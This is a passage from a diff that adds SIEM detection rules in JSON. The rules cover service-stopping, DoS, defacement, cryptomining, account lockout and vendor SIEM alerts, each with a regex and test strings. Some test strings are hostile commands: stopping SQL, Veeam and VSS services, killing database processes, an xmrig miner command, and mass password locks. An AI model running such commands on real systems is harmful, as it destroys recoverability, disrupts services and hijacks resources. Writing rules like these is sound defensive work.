+      "pattern": "(?:(?:net\\s+stop|sc(?:\\.exe)?\\s+stop|taskkill\\s+/f\\s+/im)\\s+(?:[^\\n]{0,30})(?:sql(?:servr|writer|browser|agent)?|mysql|oracle\\w*|veeam\\w*|backup\\w*|vss|exchange\\w*|mssql\\w*|postgres\\w*|msexchange\\w*|sophos|sap\\w*)\\b[^\\n]{0,200}(?:&|;|\\n)[^\\n]{0,60}(?:net\\s+stop|sc\\s+stop|taskkill))",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1489"
+      ],
+      "tags": [
+        "impact",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:net stop MSSQLSERVER & net stop VeeamBackupSvc & net stop vss",
+          "CommandLine:taskkill /f /im sqlservr.exe & taskkill /f /im veeam.exe"
+        ],
+        "no_match": [
+          "CommandLine:net stop Spooler"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IMP-005",
+      "name": "Network denial-of-service signature",
+      "description": "Network/application layer DoS reported by a sensor. Rate-based detection runs separately in ingestion.",
+      "severity": "High",
+      "category": "Impact",
+      "pattern": "(?:\\b(?:syn|udp|icmp|ack|dns|ntp|ssdp|memcached)\\s+(?:flood|amplification|reflection)\\b|(?:flood|DoS|DDoS)\\s+(?:attack\\s+)?(?:detected|attempt|mitigated)|ddos(?:\\s+protection)?\\s+(?:triggered|activated|alert)|\\bslowloris\\b|\\brudy\\s+attack\\b)",
+      "event_types": [
+        "firewall",
+        "ids",
+        "waf"
+      ],
+      "mitre": [
+        "T1498",
+        "T1499"
+      ],
+      "tags": [
+        "impact",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "fw01: SYN flood detected from 203.0.113.9 to 10.0.0.5:443",
+          "WAF: DDoS protection triggered for api.corp.example",
+          "IDS: slowloris pattern from 198.51.100.4"
+        ],
+        "no_match": [
+          "fw01: session established from 203.0.113.9 to 10.0.0.5:443"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IMP-006",
+      "name": "Web defacement or content tamper",
+      "description": "Public site content changed outside deployment.",
+      "severity": "High",
+      "category": "Impact",
+      "pattern": "(?:(?:hacked|defaced|pwned|owned)\\s+by\\s+\\S+|index\\.(?:php|html|htm|aspx?)\\s+(?:overwritten|replaced)|(?:/var/www|inetpub\\\\wwwroot)\\S*\\s+(?:modified|changed)\\s+unexpectedly)",
+      "event_types": [
+        "http",
+        "web_access",
+        "file_integrity"
+      ],
+      "mitre": [
+        "T1491.001",
+        "T1565.001"
+      ],
+      "tags": [
+        "impact",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "file-integrity: /var/www/html/index.html modified unexpectedly",
+          "WAF: response body contains \"hacked by TeamX\""
+        ],
+        "no_match": [
+          "file-integrity: /var/www/html/index.html modified by deploy pipeline job 1182"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IMP-007",
+      "name": "Cryptominer activity",
+      "description": "Mining software, pools and wallet strings (resource hijacking).",
+      "severity": "High",
+      "category": "Impact",
+      "pattern": "(?:\\b(?:xmrig|minerd|cpuminer|nbminer|t-rex|ethminer|cgminer|bfgminer|kdevtmpfsi|kinsing)\\b|stratum\\+(?:tcp|ssl)://|\\b(?:pool\\.minexmr|xmrpool|supportxmr|nanopool|2miners|f2pool|nicehash|moneroocean)\\b|\"--donate-level\"|\\bmonero\\s+(?:wallet|address)\\b)",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1496"
+      ],
+      "tags": [
+        "impact",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: ./xmrig --donate-level 1 -o stratum+tcp://pool.minexmr.com:4444",
+          "dns: query: gulf.moneroocean.stream IN A",
+          "ps: kdevtmpfsi cpu=398%"
+        ],
+        "no_match": [
+          "bash: ./build --release"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IMP-008",
+      "name": "Account access removal / mass lockout",
+      "description": "Accounts or MFA removed, locking legitimate users out.",
+      "severity": "Medium",
+      "category": "Impact",
+      "pattern": "(?:net\\s+user\\s+\\S+\\s+(?:/active:no|\\*)\\s*$|(?:usermod|passwd)\\s+(?:-L|-l|--lock)\\s+\\S+\\s*(?:&&|;)\\s*(?:usermod|passwd)\\s+(?:-L|-l)|Disable-ADAccount\\s+-Identity\\s+\\S+\\s*\\|\\s*foreach|\"eventName\"\\s*:\\s*\"(?:DeleteUser|DeleteLoginProfile|DeactivateMFADevice|DeleteVirtualMFADevice)\")",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd",
+        "cloudtrail",
+        "azure_activity",
+        "o365"
+      ],
+      "mitre": [
+        "T1531"
+      ],
+      "tags": [
+        "impact",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "{\"eventName\":\"DeactivateMFADevice\",\"userName\":\"admin\"}",
+          "bash: passwd -l alice && passwd -l bob"
+        ],
+        "no_match": [
+          "{\"eventName\":\"GetUser\"}"
+        ]
+      }
+    },
+    {
+      "id": "ENT-SIEM-001",
+      "name": "Wazuh active-response block / rootcheck finding",
+      "description": "Wazuh rootcheck / host-integrity detection of rootkit artifacts.",
+      "severity": "High",
+      "category": "Defense Evasion",
+      "pattern": "(?:rootcheck[^\\n]{0,60}(?:rootkit|trojan|hidden process|hidden file)|ossec: rootcheck|Rootkit .{0,40} detected|Hidden process detected|possible kernel level rootkit)",
+      "event_types": [
+        "wazuh"
+      ],
+      "mitre": [
+        "T1014"
+      ],
+      "tags": [
+        "defense-evasion",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "ossec: rootcheck: Rootkit 'Adore' detected by the presence of file /dev/.shit/red.tgz",
+          "wazuh: Hidden process detected: pid 4771"
+        ],
+        "no_match": [
+          "wazuh: rootcheck scan completed with no findings"
+        ]
+      }
+    },
+    {
+      "id": "ENT-SIEM-002",
+      "name": "Wazuh FIM change to critical system path",
+      "description": "File-integrity alert on a path that attackers modify to persist.",
+      "severity": "Medium",
+      "category": "Persistence",
+      "pattern": "(?:(?:File|Integrity) checksum changed[^\\n]{0,80}(?:/etc/(?:passwd|shadow|sudoers|ssh/sshd_config|crontab|cron\\.d|systemd|ld\\.so\\.preload|profile\\.d)|/usr/(?:s)?bin/|/root/\\.ssh/|C:\\\\Windows\\\\System32\\\\(?:drivers|config|Tasks)))",
+      "event_types": [
+        "wazuh",
+        "syscheck"
+      ],
+      "mitre": [
+        "T1543",
+        "T1546.004"
+      ],
+      "tags": [
+        "persistence",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "ossec: Integrity checksum changed for: '/etc/sudoers'",
+          "wazuh: File checksum changed for C:\\Windows\\System32\\Tasks\\Update"
+        ],
+        "no_match": [
+          "ossec: Integrity checksum changed for: '/home/bob/notes.txt'"
+        ]
+      }
+    },
+    {
+      "id": "ENT-SIEM-003",
+      "name": "QRadar offense with high magnitude",
+      "description": "QRadar offense of magnitude 8-10. Tactic comes from the offense categories the normalizer preserves; this rule only guarantees severity.",
+      "severity": "High",
+      "category": "SIEM Alert",
+      "pattern": "(?:qradar[^\\n]{0,80}offense[^\\n]{0,80}magnitude\\s*[=:]\\s*(?:[89]|10)\\b|offense_id\\s*[=:]\\s*\\d+[^\\n]{0,120}magnitude\\s*[=:]\\s*(?:[89]|10)\\b)",
+      "event_types": [
+        "qradar"
+      ],
+      "mitre": [],
+      "tags": [
+        "siem-alert",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "qradar offense_id=4412 description=\"Multiple Login Failures\" magnitude=9",
+          "QRadar Offense 88 magnitude: 10"
+        ],
+        "no_match": [
+          "qradar offense_id=4412 description=\"Multiple Login Failures\" magnitude=3"
+        ]
+      }
+    },
+    {
+      "id": "ENT-SIEM-004",
+      "name": "Sentinel analytic rule: multi-stage incident",
+      "description": "Sentinel Fusion correlation alerts are always worth immediate triage. Technique labels arrive from the alert itself.",
+      "severity": "High",
+      "category": "SIEM Alert",
+      "pattern": "(?:Advanced Multistage Attack Detection|Fusion\\b[^\\n]{0,60}(?:incident|alert)|Microsoft Sentinel[^\\n]{0,60}(?:Fusion|multistage))",
+      "event_types": [
+        "sentinel"
+      ],
+      "mitre": [],
+      "tags": [
+        "siem-alert",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "SecurityAlert: Advanced Multistage Attack Detection (Fusion) for user bob",
+          "Sentinel Fusion incident created for 203.0.113.9"
+        ],
+        "no_match": [
+          "SecurityAlert: Anonymous IP address sign-in"
+        ]
+      }
+    },
+    {
+      "id": "ENT-SIEM-005",
+      "name": "Elastic prebuilt rule: credential access via LSASS or SAM",
+      "description": "Elastic Security alerts naming credential-dump behaviors.",
+      "severity": "High",
+      "category": "Credential Access",
+      "pattern": "(?:kibana\\.alert\\.rule\\.name\"?\\s*[:=]\\s*\"?[^\\n\"]{0,40}(?:LSASS|Credential Dumping|SAM Registry Hive|NTDS)|(?:LSASS Memory Dump|Credential Dumping|Sensitive Registry Hive Access))",
+      "event_types": [
+        "elk"
+      ],
+      "mitre": [
+        "T1003"
+      ],
+      "tags": [
+        "credential-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "{\"kibana.alert.rule.name\":\"LSASS Memory Dump Handle Access\"}",
+          "alert: Sensitive Registry Hive Access"
+        ],
+        "no_match": [
+          "{\"kibana.alert.rule.name\":\"Network Traffic to Rare Destination Country\"}"
+        ]
+      }
+    },
+    {
+      "id": "ENT-SIEM-006",
+      "name": "Threat-intel indicator match reported by SIEM",
+      "description": "A platform correlated an event with its own threat-intel feed.",
+      "severity": "High",
+      "category": "Command and Control",
+      "pattern": "(?:threat[ _-]?intel(?:ligence)?[^\\n]{0,60}(?:match|hit|indicator|ioc)|ioc\\s+(?:match|hit)|(?:matched|matches)\\s+(?:known\\s+)?(?:malicious|threat)\\s+(?:ip|domain|indicator)|TI\\s+map\\s+(?:IP|domain|URL))",
+      "event_types": [
+        "wazuh",
+        "qradar",
+        "elk",
+        "sentinel"
+      ],
+      "mitre": [
+        "T1071"
+      ],
+      "tags": [
+        "command-and-control",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "sentinel: TI map IP entity to CommonSecurityLog matched 203.0.113.9",
+          "wazuh: threat intel match for 198.51.100.4",
+          "qradar: IOC hit on reference set Malware_IPs"
+        ],
+        "no_match": [
+          "siem: threat model review scheduled"
+        ]
+      }
+    },
+    {
+      "id": "ENT-SIEM-007",
+      "name": "Impossible travel / anomalous sign-in reported by IdP",
+      "description": "Cloud identity risk detections (Entra ID Protection, Okta, Azure AD).",
+      "severity": "High",
+      "category": "Initial Access",
+      "pattern": "(?:impossible\\s+travel|atypical\\s+travel|anonymous\\s+ip\\s+address|unfamiliar\\s+sign-?in\\s+properties|leaked\\s+credentials|malicious\\s+ip\\s+address\\s+sign-?in|token\\s+issuer\\s+anomaly|anomalous\\s+token)",
+      "event_types": [
+        "azure_activity",
+        "o365",
+        "sentinel"
+      ],
+      "mitre": [
+        "T1078.004"
+      ],
+      "tags": [
+        "initial-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "SecurityAlert: Impossible travel activity for bob@corp",
+          "IdentityProtection: Leaked credentials for alice@corp",
+          "SigninLogs: Anonymous IP address"
+        ],
+        "no_match": [
+          "SigninLogs: Successful sign-in from managed device"
+        ]
+      }
+    },
+    {
+      "id": "ENT-SIEM-008",
+      "name": "Phishing campaign reported by user or mail SIEM",
+      "description": "Mail-security alerts emitted by Defender for Office 365 and similar services.",
+      "severity": "Medium",
+      "category": "Initial Access",
+      "pattern": "(?:user[- ]reported\\s+(?:phish|message)|(?:email|mail)\\s+messages?\\s+containing\\s+malicious\\s+(?:url|file|attachment)\\s+removed\\s+after\\s+delivery|zap(?:ped)?\\s+(?:malware|phish)|campaign\\s+(?:phish|malware)\\s+detected)",
+      "event_types": [
+        "o365",
+        "sentinel"
+      ],
+      "mitre": [
+        "T1566.001",
+        "T1566.002"
+      ],
+      "tags": [
+        "initial-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "SecurityAlert: Email messages containing malicious URL removed after delivery",
+          "O365: User reported message as phishing",
+          "Defender: ZAP phish removal"
+        ],
+        "no_match": [
+          "O365: Email delivered to inbox"
+        ]
+      }
+    }
+  ]
+}
